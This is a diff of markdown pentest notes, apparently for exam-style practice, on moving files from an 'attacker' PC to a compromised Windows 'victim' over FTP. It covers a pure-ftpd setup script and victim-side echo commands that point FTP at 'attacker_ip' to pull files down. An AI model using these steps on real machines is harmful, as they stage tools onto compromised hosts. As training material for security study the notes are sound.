@@ -22,6 +22,26 @@ In victim, to get files from attacker
 ### 3.2 Use FTP to transfer files 
 * Default in most of Windows. But in interactive mode!
 * Must use ftp -s:file_containing_ftp_commands
+![image](https://user-images.githubusercontent.com/55306768/70625505-19456e80-1c55-11ea-9d72-06a90be7c29e.png)
+
+In Attacker PC, to install ftp server
+* apt-get update && apt-get install pure-ftpd
+
+In Attacker PC, create "setup-ftp"
+* #!/bin/bash
+* groupadd ftpgroup
+* useradd -g ftpgroup -d /dev/null -s /etc ftpuser
+* pure-pw useradd ftpuser -u ftpuser -d /ftphome
+* pure-pw mkdb
+* cd /etc/pure-ftpd/auth/
+* ln -s ../conf/PureDB 60pdb
+* mkdir -p /ftphome
+* chown -R ftpuser:ftpgroup /ftphome/
+* /etc/init.d/pure-ftpd restart
+
+In attacker PC, run "setup-ftp"
+* chmod 755 setup-ftp
+* /setup-ftp
 
 In victim PC, use "echo" to create a file with FTP commands
 * echo open attacker_ip 21> ftp.txt
